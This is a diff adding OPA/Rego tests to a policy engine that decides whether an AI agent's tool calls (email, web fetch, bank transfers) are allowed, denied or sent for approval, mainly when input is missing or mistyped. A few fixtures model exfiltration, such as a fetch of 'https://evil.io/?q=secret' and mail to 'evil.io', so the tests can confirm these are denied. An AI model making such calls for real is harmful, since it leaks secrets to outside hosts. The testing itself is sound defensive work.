@@ -88,8 +88,10 @@ test_tool_outside_capability_denied if {
 
 # ---------- spec 11 example: all three deny reasons ----------
 
-# The example has no when_untrusted_in_sink tier for "high", so the untrusted recipient is a hard deny.
-test_spec11_example_denied_with_three_reasons if {
+# NOT the real bundle: spec 11 lists SINK_INTEGRITY:to only because the tier is overridden here.
+# With the real bundle (spec 13.2 behaviour, user decision) an untrusted recipient on a high-risk
+# tool is an approval, not a deny; that is pinned in Go (TestSpec11WithRealBundle).
+test_spec11_example_three_reasons_only_with_overridden_tier if {
 	d := toolcall.decision with input as {
 		"run": {"id": "run_01", "user": "u_priya", "agent": "ops-assistant", "step": 3},
 		"capability": {"tools": ["mail.send_email"], "constraints": {"mail.send_email": {"to_domains": ["acme.test"]}}},
@@ -335,4 +337,163 @@ test_missing_uncovered_list_counts_as_uncovered if {
 test_amount_missing_denied if {
 	i := json.remove(transfer_input(5, trusted), ["args/amount/literal"])
 	"CAPABILITY_CONSTRAINT:banking.schedule_transfer.max_amount_without_approval" in toolcall.deny with input as i with data.bundle as bundle
+}
+
+# ---------- review fixes: input that is missing, empty-but-required or wrong-typed never allows ----------
+
+tiers := {"high": ["mail.send_email", "web.fetch"], "critical": ["banking.schedule_transfer"], "low": ["docs.read_doc"]}
+
+# I1: recipient domains missing / empty / wrong type
+test_recipient_domains_missing_denied if {
+	i := json.remove(mail_input(trusted, trusted, internal_rcpt), ["recipients/domains"])
+	toolcall.deny == {"CAPABILITY_CONSTRAINT:mail.send_email.to_domains"} with input as i with data.bundle as bundle
+}
+
+test_recipient_domains_empty_denied if {
+	rcpt := {"external": true, "domains": [], "uncovered": []}
+	toolcall.deny == {"CAPABILITY_CONSTRAINT:mail.send_email.to_domains"} with input as mail_input(trusted, trusted, rcpt) with data.bundle as bundle
+}
+
+test_recipient_domains_wrong_type_denied if {
+	rcpt := {"external": false, "domains": "acme.test", "uncovered": []}
+	toolcall.deny == {"CAPABILITY_CONSTRAINT:mail.send_email.to_domains"} with input as mail_input(trusted, trusted, rcpt) with data.bundle as bundle
+}
+
+test_recipient_domains_absent_recipient_arg_not_denied if {
+	# the optional recipient param was not passed: nothing to check
+	i := json.remove(mail_input(trusted, trusted, {"external": false, "domains": [], "uncovered": []}), ["args/to"])
+	count(toolcall.deny) == 0 with input as i with data.bundle as bundle
+}
+
+# I2: empty / wrong sinks must not switch constraints off
+test_empty_sinks_high_risk_denied_with_constraint if {
+	i := object.union(fetch_input("https://evil.io/?q=secret", []), {"tool": {"sinks": []}})
+	d := toolcall.decision with input as i with data.bundle as bundle
+	d.effect == "deny"
+	d.reasons == {"UNANNOTATED_HIGH_RISK_TOOL", "CAPABILITY_CONSTRAINT:web.fetch.url_allowlist"}
+}
+
+test_sinks_wrong_type_denied if {
+	i := object.union(fetch_input("https://docs.acme.test/a", []), {"tool": {"sinks": "url"}})
+	d := toolcall.decision with input as i with data.bundle as bundle
+	d.effect == "deny"
+	"UNANNOTATED_HIGH_RISK_TOOL" in d.reasons
+}
+
+test_constraint_without_matching_sink_kind_denied_even_low_risk if {
+	i := {
+		"tool": {"name": "web.fetch", "risk": "low", "annotated": true, "sinks": [{"param": "x", "kind": "data"}]},
+		"capability": {"tools": ["web.fetch"], "constraints": {}},
+		"args": {"x": {"label": trusted}},
+		"recipients": {"domains": [], "uncovered": []},
+	}
+	toolcall.deny == {"CAPABILITY_CONSTRAINT:web.fetch.url_allowlist"} with input as i with data.bundle as {"constraints": bundle.constraints}
+}
+
+test_amount_constraint_without_amount_sink_denied if {
+	i := object.union(transfer_input(5, trusted), {"tool": {"sinks": [{"param": "memo", "kind": "data"}]}})
+	"CAPABILITY_CONSTRAINT:banking.schedule_transfer.max_amount_without_approval" in toolcall.deny with input as i with data.bundle as bundle
+}
+
+# I3: risk comes from the bundle; unknown risk denies
+test_missing_risk_unlisted_tool_denied if {
+	i := json.remove(mail_input(trusted, trusted, internal_rcpt), ["tool/risk"])
+	toolcall.deny == {"TOOL_RISK_UNKNOWN"} with input as i with data.bundle as bundle
+}
+
+test_unknown_risk_value_denied if {
+	i := object.union(mail_input(trusted, trusted, internal_rcpt), {"tool": {"risk": "none"}})
+	toolcall.deny == {"TOOL_RISK_UNKNOWN"} with input as i with data.bundle as bundle
+}
+
+test_bundle_tier_overrides_missing_input_risk if {
+	i := json.remove(transfer_input(0, trusted), ["tool/risk"])
+	d := toolcall.decision with input as i with data.bundle as object.union(bundle, {"risk_tiers": tiers})
+	d.effect == "require_approval"
+	d.reasons == {"CRITICAL_TOOL"}
+}
+
+test_bundle_tier_overrides_lowered_input_risk if {
+	i := object.union(transfer_input(0, trusted), {"tool": {"risk": "low"}})
+	d := toolcall.decision with input as i with data.bundle as object.union(bundle, {"risk_tiers": tiers})
+	d.effect == "require_approval"
+	d.reasons == {"CRITICAL_TOOL"}
+}
+
+test_bundle_tier_applies_approval_tier if {
+	# the registry says medium, the bundle says high: an untrusted recipient goes to approval, not deny
+	i := object.union(mail_input(untrusted, trusted, internal_rcpt), {"tool": {"risk": "medium"}})
+	d := toolcall.decision with input as i with data.bundle as object.union(bundle, {"risk_tiers": tiers})
+	d.effect == "require_approval"
+}
+
+# I4: URL args must declare embedded_values
+test_url_missing_embedded_values_denied if {
+	i := json.remove(fetch_input("https://docs.acme.test/?q=secret", []), ["args/url/embedded_values"])
+	toolcall.deny == {"INPUT_INCOMPLETE:url.embedded_values"} with input as i with data.bundle as bundle
+}
+
+test_url_embedded_values_wrong_type_denied if {
+	toolcall.deny == {"INPUT_INCOMPLETE:url.embedded_values"} with input as fetch_input("https://docs.acme.test/a", "none") with data.bundle as bundle
+}
+
+test_url_empty_embedded_values_allowed if {
+	d := toolcall.decision with input as fetch_input("https://docs.acme.test/a", []) with data.bundle as bundle
+	d.effect == "allow"
+}
+
+# M1: endorsed must be boolean true
+test_endorsed_string_is_not_endorsement if {
+	label := {"integrity": "untrusted", "confidentiality": "internal", "endorsed": "false"}
+	i := object.union(mail_input(label, trusted, internal_rcpt), {"tool": {"risk": "medium"}})
+	toolcall.deny == {"SINK_INTEGRITY:to"} with input as i with data.bundle as bundle
+}
+
+test_endorsed_string_is_not_endorsement_in_approval_tier if {
+	label := {"integrity": "untrusted", "confidentiality": "internal", "endorsed": "true"}
+	toolcall.approval == {"UNTRUSTED_IN_SINK:to"} with input as mail_input(label, trusted, internal_rcpt) with data.bundle as bundle
+}
+
+test_external_mail_flag_string_does_not_enable_approval_path if {
+	rcpt := {"external": true, "domains": ["evil.io"], "uncovered": []}
+	b := object.union(bundle, {"approval": {"external_mail_allowed_with_approval": "true"}})
+	toolcall.deny == {"CAPABILITY_CONSTRAINT:mail.send_email.to_domains"} with input as mail_input(trusted, trusted, rcpt) with data.bundle as b
+}
+
+# M6: wrong-typed input denies in non-strict evaluation too (opa test is non-strict)
+test_uncovered_wrong_type_denied if {
+	rcpt := {"external": false, "domains": ["acme.test"], "uncovered": 5}
+	toolcall.deny == {"CONFIDENTIALITY_EXCEEDS_READERS:body"} with input as mail_input(trusted, conf, rcpt) with data.bundle as bundle
+}
+
+test_args_wrong_type_denied if {
+	i := object.union(mail_input(trusted, trusted, internal_rcpt), {"args": "x"})
+	d := toolcall.decision with input as i with data.bundle as bundle
+	d.effect == "deny"
+	"INPUT_INCOMPLETE:args" in d.reasons
+}
+
+test_args_missing_denied if {
+	i := json.remove(mail_input(trusted, trusted, internal_rcpt), ["args"])
+	"INPUT_INCOMPLETE:args" in toolcall.deny with input as i with data.bundle as bundle
+}
+
+test_recipients_missing_denied if {
+	i := json.remove(mail_input(trusted, trusted, internal_rcpt), ["recipients"])
+	"INPUT_INCOMPLETE:recipients" in toolcall.deny with input as i with data.bundle as bundle
+}
+
+test_capability_tools_wrong_type_denied if {
+	i := object.union(mail_input(trusted, trusted, internal_rcpt), {"capability": {"tools": "mail.send_email"}})
+	"INPUT_INCOMPLETE:capability.tools" in toolcall.deny with input as i with data.bundle as bundle
+}
+
+test_tool_name_missing_denied if {
+	i := json.remove(mail_input(trusted, trusted, internal_rcpt), ["tool/name"])
+	"INPUT_INCOMPLETE:tool.name" in toolcall.deny with input as i with data.bundle as bundle
+}
+
+test_empty_input_denied if {
+	d := toolcall.decision with input as {} with data.bundle as bundle
+	d.effect == "deny"
 }
